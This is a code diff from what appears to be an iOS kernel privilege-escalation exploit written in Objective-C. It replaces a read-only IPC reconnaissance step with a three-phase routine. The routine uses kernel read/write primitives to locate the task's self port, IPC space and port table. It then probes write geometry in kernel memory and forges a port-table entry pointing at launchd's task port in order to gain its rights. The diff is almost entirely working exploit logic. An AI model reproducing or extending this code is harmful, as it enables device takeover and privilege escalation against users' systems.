@@ -1646,124 +1646,277 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v104: B1b — IPC recon + write-back diagnostic
-    // Part 1: scan task pointers for itk_self (read-only, safe)
-    // Part 2: write-back same value to task+0x3c8 (writable test, last)
+    // v104: B1b — Phase 1 (IPC recon) + Phase 2 (scratch geometry) + Phase 3 (forge)
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
+    int selfOff = -1, selfPortRefOff = -1, spaceTableOff = -1;
+    uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
+    uint32_t ipcTableSize = 0;
+    uint64_t launchdTask = 0, launchdPort = 0;
+    int freeIdx = -1;
+    uint64_t freeEntryAddr = 0;
+    uint64_t taskAddr = 0;
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
-        // ===== Get task address =====
-        uint64_t taskAddr = 0;
+        // ========== PHASE 1: IPC reconnaissance (read-only) ==========
+        [self writeRunLog:@"P1_SYNC === PHASE 1: IPC recon ==="];
+
+        // 1a: task address
         krw_kreadbuf(myProcRo + 0x08, &taskAddr, sizeof(taskAddr));
-        uint64_t t3c8val = 0;
-        if ([self chainLooksLikeKernelPointer:taskAddr])
-            krw_kreadbuf(taskAddr + 0x3c8, &t3c8val, sizeof(t3c8val));
+        [self writeRunLog:[NSString stringWithFormat:@"P1_SYNC task=%#llx", taskAddr]];
+        if (![self chainLooksLikeKernelPointer:taskAddr]) {
+            [self writeRunLog:@"P1_SYNC ABORT bad task"];
+            goto phase2;
+        }
+
+        // 1b: read task[0:0x200] — pointer map
+        uint8_t taskBuf[0x200];
+        memset(taskBuf, 0, sizeof(taskBuf));
+        krw_kreadbuf(taskAddr, taskBuf, sizeof(taskBuf));
+
+        int nKptr = 0;
+        [self writeRunLog:@"P1_MAP kptrs:"];
+        for (int off = 0; off < 0x200; off += 8) {
+            uint64_t val;
+            memcpy(&val, taskBuf + off, 8);
+            if (![self chainLooksLikeKernelPointer:val]) continue;
+            nKptr++;
+            NSString *tag = @"";
+            if (val == p) tag = @" =PROC";
+            else if (val == myProcRo) tag = @" =P_RO";
+            else if (val == myUcred) tag = @" =UCRED";
+            [self writeRunLog:[NSString stringWithFormat:
+                @"P1_MAP +%#x=%#llx%@", off, val, tag]];
+        }
+        [self writeRunLog:[NSString stringWithFormat:@"P1_MAP total=%d", nKptr]];
+
+        // 1c: scan for itk_self — priority candidates first, then others
+        [self writeRunLog:@"P1_ITK scanning for back-ref to task..."];
+        int priOff[] = {0x30, 0x38, 0x50, 0x58, 0x60, 0x68, 0xa0, 0xa8};
+        int candidates[64];
+        int nCand = 0;
+        for (int i = 0; i < 8; i++) candidates[nCand++] = priOff[i];
+        for (int off = 0; off < 0x200; off += 8) {
+            BOOL dup = NO;
+            for (int i = 0; i < 8; i++) if (priOff[i] == off) { dup = YES; break; }
+            if (dup) continue;
+            uint64_t val;
+            memcpy(&val, taskBuf + off, 8);
+            if ([self chainLooksLikeKernelPointer:val]) candidates[nCand++] = off;
+        }
+        int nScanned = 0;
+        for (int ci = 0; ci < nCand && nScanned < 15 && selfOff < 0; ci++) {
+            int off = candidates[ci];
+            if (off >= 0x200) continue;
+            uint64_t cand;
+            memcpy(&cand, taskBuf + off, 8);
+            if (![self chainLooksLikeKernelPointer:cand]) continue;
+            if (cand == p || cand == myProcRo || cand == myUcred) continue;
+            nScanned++;
+            uint8_t portBuf[0x60];
+            memset(portBuf, 0, sizeof(portBuf));
+            krw_kreadbuf(cand, portBuf, sizeof(portBuf));
+            for (int poff = 0; poff < 0x60; poff += 8) {
+                uint64_t val;
+                memcpy(&val, portBuf + poff, 8);
+                if (val == taskAddr) {
+                    selfOff = off;
+                    selfPortRefOff = poff;
+                    selfPort = cand;
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"P1_ITK HIT task+%#x -> %#llx back_ref at port+%#x",
+                        off, cand, poff]];
+                    break;
+                }
+            }
+            if (selfOff < 0) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P1_ITK miss task+%#x -> %#llx", off, cand]];
+            }
+        }
         [self writeRunLog:[NSString stringWithFormat:
-            @"REF_SYNC task=%#llx t3c8=%#llx myProcRo=%#llx ok=%d",
-            taskAddr, t3c8val, myProcRo, (t3c8val == myProcRo) ? 1 : 0]];
+            @"P1_ITK done scanned=%d selfOff=%d port=%#llx refOff=%d",
+            nScanned, selfOff, selfPort, selfPortRefOff]];
 
-        // ===== Part 1: IPC recon — scan task for itk_self =====
-        if ([self chainLooksLikeKernelPointer:taskAddr]) {
-            [self writeRunLog:@"IPC_SYNC — scanning task 0x110 B for itk_self"];
-            uint8_t taskBuf[0x110];
-            memset(taskBuf, 0, sizeof(taskBuf));
-            krw_kreadbuf(taskAddr, taskBuf, sizeof(taskBuf));
-
-            int selfOff = -1;
-            int selfPortOff = -1;
-            uint64_t selfPort = 0;
-            int nCand = 0;
-            for (int off = 0x28; off < 0x110; off += 8) {
+        // 1d: IPC space — check near itk_self
+        if (selfOff >= 0) {
+            int nearOff[] = {selfOff - 8, selfOff - 16, selfOff + 8,
+                             selfOff + 16, selfOff - 24, selfOff + 24};
+            for (int ni = 0; ni < 6 && spaceTableOff < 0; ni++) {
+                int off = nearOff[ni];
+                if (off < 0 || off >= 0x200) continue;
                 uint64_t cand;
                 memcpy(&cand, taskBuf + off, 8);
                 if (![self chainLooksLikeKernelPointer:cand]) continue;
-                nCand++;
-                uint8_t portBuf[0x80];
-                memset(portBuf, 0, sizeof(portBuf));
-                krw_kreadbuf(cand, portBuf, sizeof(portBuf));
-                for (int poff = 0; poff < 0x80; poff += 8) {
-                    uint64_t val;
-                    memcpy(&val, portBuf + poff, 8);
-                    if (val == taskAddr) {
-                        selfOff = off;
-                        selfPortOff = poff;
-                        selfPort = cand;
+                if (cand == selfPort || cand == p || cand == myProcRo || cand == myUcred)
+                    continue;
+                uint8_t spaceBuf[0x60];
+                memset(spaceBuf, 0, sizeof(spaceBuf));
+                krw_kreadbuf(cand, spaceBuf, sizeof(spaceBuf));
+                for (int soff = 0; soff < 0x50; soff += 8) {
+                    uint64_t tblCand;
+                    memcpy(&tblCand, spaceBuf + soff, 8);
+                    if (![self chainLooksLikeKernelPointer:tblCand]) continue;
+                    uint32_t sizeCand;
+                    memcpy(&sizeCand, spaceBuf + soff + 8, 4);
+                    if (sizeCand >= 32 && sizeCand <= 65536
+                        && (sizeCand & (sizeCand - 1)) == 0) {
+                        spaceTableOff = soff;
+                        ipcSpace = cand;
+                        ipcTable = tblCand;
+                        ipcTableSize = sizeCand;
                         [self writeRunLog:[NSString stringWithFormat:
-                            @"IPC_SYNC HIT task+%#x -> %#llx has task at port+%#x",
-                            off, cand, poff]];
+                            @"P1_IPC HIT task+%#x -> space=%#llx tbl=%#llx sz=%u (space+%#x)",
+                            off, cand, tblCand, sizeCand, soff]];
+                        break;
                     }
                 }
-                if (selfOff < 0) {
+                if (spaceTableOff < 0) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"IPC_SYNC task+%#x -> %#llx no_task_ref", off, cand]];
-                }
-            }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"IPC_SYNC summary cand=%d selfOff=%d selfPortOff=%d port=%#llx",
-                nCand, selfOff, selfPortOff, selfPort]];
-
-            // If itk_self found, read launchd's task port at same offset
-            if (selfOff >= 0 && [self chainLooksLikeKernelPointer:launchdProcRo]) {
-                uint64_t launchdTask = 0;
-                krw_kreadbuf(launchdProcRo + 0x08, &launchdTask, sizeof(launchdTask));
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"IPC_SYNC launchd_task=%#llx", launchdTask]];
-                if ([self chainLooksLikeKernelPointer:launchdTask]) {
-                    uint64_t launchdPort = 0;
-                    krw_kreadbuf(launchdTask + selfOff, &launchdPort, sizeof(launchdPort));
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"IPC_SYNC launchd_port=%#llx (at task+%#x)", launchdPort, selfOff]];
-                    if ([self chainLooksLikeKernelPointer:launchdPort]) {
-                        uint8_t lpBuf[0x80];
-                        memset(lpBuf, 0, sizeof(lpBuf));
-                        krw_kreadbuf(launchdPort, lpBuf, sizeof(lpBuf));
-                        uint64_t lpTask = 0;
-                        memcpy(&lpTask, lpBuf + selfPortOff, 8);
-                        [self writeRunLog:[NSString stringWithFormat:
-                            @"IPC_SYNC launchd_port+%#x=%#llx match_lt=%d",
-                            selfPortOff, lpTask, (lpTask == launchdTask) ? 1 : 0]];
-                    }
-                }
-            }
-
-            // Also dump task+0x100..+0x110 for IPC space candidates
-            [self writeRunLog:@"IPC_SYNC — task pointer map (kptrs only):"];
-            for (int off = 0; off < 0x110; off += 8) {
-                uint64_t val;
-                memcpy(&val, taskBuf + off, 8);
-                if ([self chainLooksLikeKernelPointer:val]) {
-                    NSString *tag = @"";
-                    if (off == selfOff) tag = @" ***ITK_SELF***";
-                    else if (val == p) tag = @" ***PROC***";
-                    else if (val == myProcRo) tag = @" ***P_RO***";
-                    else if (val == myUcred) tag = @" ***UCRED***";
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"IPC_SYNC  +%#x = %#llx%@", off, val, tag]];
+                        @"P1_IPC miss task+%#x -> %#llx", off, cand]];
                 }
             }
         }
 
-        // ===== Part 2: write-back test (same value, LAST) =====
-        if ([self chainLooksLikeKernelPointer:taskAddr] && t3c8val == myProcRo) {
+        // 1e: dump IPC table (first 16 entries, 0x10 bytes each assumed)
+        if ([self chainLooksLikeKernelPointer:ipcTable] && ipcTableSize > 0) {
             [self writeRunLog:[NSString stringWithFormat:
-                @"WB_SYNC BEFORE task+0x3c8 <- %#llx (same)", t3c8val]];
-            int wbs = krw_kwrite64_f2b(taskAddr + 0x3c8, t3c8val);
+                @"P1_TBL reading table %#llx size=%u", ipcTable, ipcTableSize]];
+            uint8_t tblBuf[0x180];
+            memset(tblBuf, 0, sizeof(tblBuf));
+            int dumpBytes = (ipcTableSize < 24) ? (int)ipcTableSize * 16 : 0x180;
+            if (dumpBytes > 0x180) dumpBytes = 0x180;
+            krw_kreadbuf(ipcTable, tblBuf, dumpBytes);
+            for (int i = 0; i < dumpBytes / 16 && i < 24; i++) {
+                uint64_t ieObj;
+                uint32_t ieBits, ieIdx;
+                memcpy(&ieObj,  tblBuf + i * 16,      8);
+                memcpy(&ieBits, tblBuf + i * 16 + 8,  4);
+                memcpy(&ieIdx,  tblBuf + i * 16 + 12, 4);
+                NSString *st = (ieObj == 0) ? @"FREE" : @"used";
+                if (ieObj == 0 && freeIdx < 0 && i > 0) {
+                    freeIdx = i;
+                    freeEntryAddr = ipcTable + (uint64_t)i * 16;
+                }
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P1_TBL [%2d] obj=%#llx bits=%#010x idx=%#x %@",
+                    i, ieObj, ieBits, ieIdx, st]];
+            }
             [self writeRunLog:[NSString stringWithFormat:
-                @"WB_SYNC AFTER ws=%d", wbs]];
-            uint64_t t3c8rb = 0;
-            krw_kreadbuf(taskAddr + 0x3c8, &t3c8rb, sizeof(t3c8rb));
+                @"P1_TBL freeIdx=%d addr=%#llx", freeIdx, freeEntryAddr]];
+        }
+
+        // 1f: launchd task port
+        if (selfOff >= 0 && [self chainLooksLikeKernelPointer:launchdProcRo]) {
+            krw_kreadbuf(launchdProcRo + 0x08, &launchdTask, sizeof(launchdTask));
             [self writeRunLog:[NSString stringWithFormat:
-                @"WB_SYNC rb=%#llx match=%d", t3c8rb, (t3c8rb == t3c8val) ? 1 : 0]];
+                @"P1_LT launchd_task=%#llx", launchdTask]];
+            if ([self chainLooksLikeKernelPointer:launchdTask]) {
+                krw_kreadbuf(launchdTask + selfOff, &launchdPort, sizeof(launchdPort));
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P1_LT launchd_port=%#llx (task+%#x)", launchdPort, selfOff]];
+                if ([self chainLooksLikeKernelPointer:launchdPort]) {
+                    uint8_t lpBuf[0x60];
+                    memset(lpBuf, 0, sizeof(lpBuf));
+                    krw_kreadbuf(launchdPort, lpBuf, sizeof(lpBuf));
+                    uint64_t lpBack = 0;
+                    memcpy(&lpBack, lpBuf + selfPortRefOff, 8);
+                    [self writeRunLog:[NSString stringWithFormat:
+                        @"P1_LT verify port+%#x=%#llx match=%d",
+                        selfPortRefOff, lpBack, (lpBack == launchdTask) ? 1 : 0]];
+                }
+            }
+        }
+        [self writeRunLog:[NSString stringWithFormat:
+            @"P1_DONE selfOff=%d space=%#llx table=%#llx tblSz=%u freeIdx=%d ltPort=%#llx",
+            selfOff, ipcSpace, ipcTable, ipcTableSize, freeIdx, launchdPort]];
+
+phase2:
+        // ========== PHASE 2: scratch geometry (~4 ops) ==========
+        [self writeRunLog:@"P2_SYNC === PHASE 2: scratch geometry ==="];
+
+        // 2a: write64Max geometry — write at scratch+0x2850, read [0x2810,0x2890)
+        uint64_t geoBase = scratch + 0x2810;
+        uint64_t geoTarget = scratch + 0x2850;
+        uint64_t geoPattern = 0xAAAABBBBCCCCDDDDULL;
+        uint8_t geoBefore[0x80], geoAfter[0x80];
+        memset(geoBefore, 0, sizeof(geoBefore));
+        memset(geoAfter, 0, sizeof(geoAfter));
+        krw_kreadbuf(geoBase, geoBefore, sizeof(geoBefore));
+        int geoWs = krw_kwrite64_exact(geoTarget, geoPattern);
+        krw_kreadbuf(geoBase, geoAfter, sizeof(geoAfter));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"P2_GEO exact ws=%d target=%#llx", geoWs, geoTarget]];
+        for (int off = 0; off < 0x80; off += 8) {
+            uint64_t before, after;
+            memcpy(&before, geoBefore + off, 8);
+            memcpy(&after,  geoAfter  + off, 8);
+            if (before != after) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P2_GEO +%#x: %#llx -> %#llx", off, before, after]];
+            }
+        }
+
+        // 2b: delta28 wide window — F2-B at scratch+0x2900, read [0x28c0,0x2960)
+        uint64_t d28Base = scratch + 0x28c0;
+        uint64_t d28Target = scratch + 0x2900;
+        uint64_t d28Pattern = 0xD28DD28DD28DD28DULL;
+        uint8_t d28Before[0xa0], d28After[0xa0];
+        memset(d28Before, 0, sizeof(d28Before));
+        memset(d28After, 0, sizeof(d28After));
+        krw_kreadbuf(d28Base, d28Before, sizeof(d28Before));
+        int d28Ws = krw_kwrite64_f2b(d28Target, d28Pattern);
+        krw_kreadbuf(d28Base, d28After, sizeof(d28After));
+        [self writeRunLog:[NSString stringWithFormat:
+            @"P2_D28 f2b ws=%d target=%#llx (delta28=+0x18)", d28Ws, d28Target]];
+        for (int off = 0; off < 0xa0; off += 8) {
+            uint64_t before, after;
+            memcpy(&before, d28Before + off, 8);
+            memcpy(&after,  d28After  + off, 8);
+            if (before != after) {
+                int relTarget = (int)((d28Base + off) - d28Target);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P2_D28 +%#x (target%+d): %#llx -> %#llx",
+                    off, relTarget, before, after]];
+            }
+        }
+
+        // ========== PHASE 3: forge (conditional, LAST) ==========
+        if (freeIdx > 0 && [self chainLooksLikeKernelPointer:launchdPort]
+            && [self chainLooksLikeKernelPointer:freeEntryAddr]) {
+            [self writeRunLog:@"P3_SYNC === PHASE 3: forge ==="];
+            [self writeRunLog:[NSString stringWithFormat:
+                @"P3_SYNC BEFORE ie[%d].obj @ %#llx <- %#llx (launchd port)",
+                freeIdx, freeEntryAddr, launchdPort]];
+            int forgeWs = krw_kwrite64_f2b(freeEntryAddr, launchdPort);
+            [self writeRunLog:[NSString stringWithFormat:
+                @"P3_SYNC AFTER ws=%d", forgeWs]];
+            uint64_t forgeRb = 0;
+            krw_kreadbuf(freeEntryAddr, &forgeRb, sizeof(forgeRb));
+            [self writeRunLog:[NSString stringWithFormat:
+                @"P3_SYNC rb=%#llx match=%d",
+                forgeRb, (forgeRb == launchdPort) ? 1 : 0]];
+            if (forgeRb == launchdPort) {
+                [self writeRunLog:@"P3_SYNC FORGE OK — ie_object planted"];
+                uint32_t forgedBits = 0;
+                krw_kreadbuf(freeEntryAddr + 8, &forgedBits, sizeof(forgedBits));
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"P3_SYNC ie_bits=%#010x (need SEND=0x00010000)", forgedBits]];
+            }
         } else {
-            [self writeRunLog:@"WB_SYNC SKIP — bad task or t3c8 mismatch"];
+            NSString *reason = @"unknown";
+            if (freeIdx <= 0) reason = @"no free entry";
+            else if (![self chainLooksLikeKernelPointer:launchdPort])
+                reason = @"no launchd port";
+            [self writeRunLog:[NSString stringWithFormat:
+                @"P3_SYNC SKIP — %@", reason]];
         }
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v104: ipc_recon escalated=%d proc=%#llx",
-        escalated ? 1 : 0, p]];
+        @"B1b v104: forge selfOff=%d freeIdx=%d ltPort=%#llx proc=%#llx",
+        selfOff, freeIdx, launchdPort, p]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
